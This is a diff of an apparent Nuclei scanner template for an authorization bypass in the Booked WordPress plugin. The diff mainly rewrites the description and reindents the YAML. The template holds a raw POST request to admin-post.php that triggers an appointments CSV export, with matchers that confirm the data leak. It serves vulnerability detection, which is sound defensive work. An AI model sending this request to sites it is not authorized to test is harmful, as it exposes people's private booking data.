@@ -4,13 +4,13 @@ info:
   name: Booked < 2.2.6 - Broken Authentication
   author: random-robbie
   severity: high
-  description: |
-    The Booked plugin for WordPress is vulnerable to authorization bypass due to missing capability checks on several functions hooked via AJAX actions in versions up to, and including, 2.2.5. This makes it possible for authenticated attackers with subscriber-level permissions and above to execute several unauthorized actions.
+  description: |-
+    The Booked WordPress plugin has a security flaw allowing users with basic access to export sensitive data. This unauthorized access could expose private information. The IT team should update the Booked plugin to a secure version.
   remediation: Fixed in version 2.2.6
   reference:
-    - https://codecanyon.net/item/booked-appointments-appointment-booking-for-wordpress/9466968
-    - http://boxyupdates.com/changelog.php?p=booked
-    - https://wpscan.com/vulnerability/10107
+  - https://codecanyon.net/item/booked-appointments-appointment-booking-for-wordpress/9466968
+  - http://boxyupdates.com/changelog.php?p=booked
+  - https://wpscan.com/vulnerability/10107
   classification:
     cpe: cpe:2.3:a:twinkletoessoftware:booked:*:*:*:*:*:*:*:*
   metadata:
@@ -24,30 +24,30 @@ info:
   tags: wordpress,wpscan,wp-plugin,wp,booked,bypass,vuln
 
 http:
-  - raw:
-      - |
-        POST /wp-admin/admin-post.php HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+- raw:
+  - |
+    POST /wp-admin/admin-post.php HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
 
-        booked_export_appointments_csv=
+    booked_export_appointments_csv=
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - "End Time"
-          - "Start Time"
-          - "Calendar"
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - "End Time"
+    - "Start Time"
+    - "Calendar"
+    condition: and
 
-      - type: word
-        part: header
-        words:
-          - text/csv
+  - type: word
+    part: header
+    words:
+    - text/csv
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a00473045022051ee5aaec84a8fa714208764aa504c27d955b8ba08e3230a4dbda1b751df264f022100c796337ad3efbb27e723490c6d4e653e0c70bf0649845465b17cf48967faf6ef:922c64590222798bb761d5b6d8e72950
